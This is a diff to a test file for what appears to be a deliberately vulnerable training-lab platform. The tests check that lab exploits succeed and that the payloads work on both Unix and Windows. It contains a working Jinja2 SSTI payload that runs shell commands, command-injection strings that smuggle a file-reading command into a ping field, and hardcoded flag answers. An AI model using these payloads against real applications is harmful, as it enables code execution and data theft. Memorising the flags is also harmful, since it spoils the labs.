@@ -15,7 +15,7 @@ os.environ["KILAS_DB_PATH"] = os.path.join(tempfile.mkdtemp(prefix="kilas_test_"
 BASE_DIR = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 sys.path.insert(0, BASE_DIR)
 
-from core.config import LABS, LABS_BY_ID
+from core.config import LABS, LABS_BY_ID, target_url
 from core.crypto import verify_flag
 from core.database import init_platform_db, get_platform_stats, is_lab_solved, record_solve
 from core.manager import process_manager
@@ -77,7 +77,8 @@ def test_labs_lifecycle():
         time.sleep(1.0)
         assert process_manager.is_running(lab_id), f"{lab_id} is not running after start"
 
-        target_base = f"http://127.0.0.1:{port}"
+        # LAN address, exactly what a Kali VM / other OS would scan (never the loopback)
+        target_base = target_url(port)
 
         # 2. HTTP connectivity check
         res = http_client.get(target_base, timeout=4)
@@ -165,8 +166,10 @@ def test_labs_lifecycle():
 
         elif lab_id == "lab_11_ssti":
             # Test SSTI Jinja2 execution
+            # Same SSTI, host shell differs: cat (Unix) vs type (Windows)
+            read_flag = "type flag.txt" if os.name == "nt" else "cat flag.txt"
             r_ssti = http_client.post(f"{target_base}/api/template/preview", json={
-                "template_content": "{{ lipsum.__globals__['os'].popen('cat flag.txt').read() }}"
+                "template_content": "{{ lipsum.__globals__['os'].popen('" + read_flag + "').read() }}"
             }, timeout=3)
             assert "KILAS{sst1_j1nj42_mro_c0d3_3x3c_41b8c0}" in r_ssti.text, f"SSTI failed: {r_ssti.text}"
             print("    ✓ SSTI Jinja2 command execution verified")
@@ -183,8 +186,9 @@ def test_labs_lifecycle():
             print("    ✓ Insecure deserialization payload ingestion verified")
 
         elif lab_id == "lab_13_cmdi":
-            # Test Command Injection with ${IFS} bypass
-            r_cmdi = http_client.post(f"{target_base}/api/diagnostics/ping", json={"host": "127.0.0.1;cat${IFS}flag_vault.txt"}, timeout=4)
+            # Test Command Injection: space-free read per host shell (bash ${IFS} vs cmd.exe redirection)
+            cmdi_payload = "127.0.0.1&more<flag_vault.txt" if os.name == "nt" else "127.0.0.1;cat${IFS}flag_vault.txt"
+            r_cmdi = http_client.post(f"{target_base}/api/diagnostics/ping", json={"host": cmdi_payload}, timeout=4)
             assert "KILAS{cmd_1nj3ct10n_byp4ss_f1lt3r_71d90e}" in r_cmdi.text, f"Command injection failed: {r_cmdi.text}"
             print("    ✓ Command injection with space filter bypass verified")
 
